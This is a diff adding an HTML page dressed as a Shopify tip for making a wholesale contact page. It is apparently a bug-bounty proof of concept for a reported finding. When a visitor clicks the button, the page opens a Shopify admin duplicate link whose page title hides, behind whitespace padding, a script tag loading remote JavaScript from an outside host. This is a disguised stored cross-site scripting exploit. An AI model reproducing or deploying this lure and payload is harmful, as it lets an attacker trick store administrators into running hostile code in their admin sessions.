@@ -1,0 +1,16 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><title>Shopify tip: a second contact page</title>
+<body style="font:18px sans-serif;margin:40px;max-width:800px">
+<h1>Tip: give wholesale buyers their own contact page</h1>
+<p>Shopify can copy your Contact page for you. Click below, then press <b>Duplicate</b>.</p>
+<button id="go" style="font-size:20px;padding:12px 20px">Copy my contact page</button>
+<p style="color:#777;font-size:14px">Security test for finding 5403, own development store xenoids-sh4-b only.</p>
+<pre id="log" style="font-size:14px"></pre>
+<script>
+const STORE='xenoids-sh4-b', PAGE='171104960591', JS='https://xenoids.github.io/poc/p/6eqxtsgr3y/p.js';
+const title='Contact'+' '.repeat(160)+'<script src='+JS+'><\/script>';
+const link='https://admin.shopify.com/store/'+STORE+'/pages/'+PAGE+'/duplicate?pageTitle='+encodeURIComponent(title);
+const log=x=>document.getElementById('log').textContent+=new Date().toISOString().slice(11,19)+' '+x+'\n';
+let w,last;
+document.getElementById('go').onclick=()=>{w=window.open(link,'_blank');last='';const t=setInterval(()=>{let s;try{s='closed='+w.closed+' frames='+w.length}catch(e){s=''+e}if(s!==last){last=s;log(s)}},200)};
+</script>
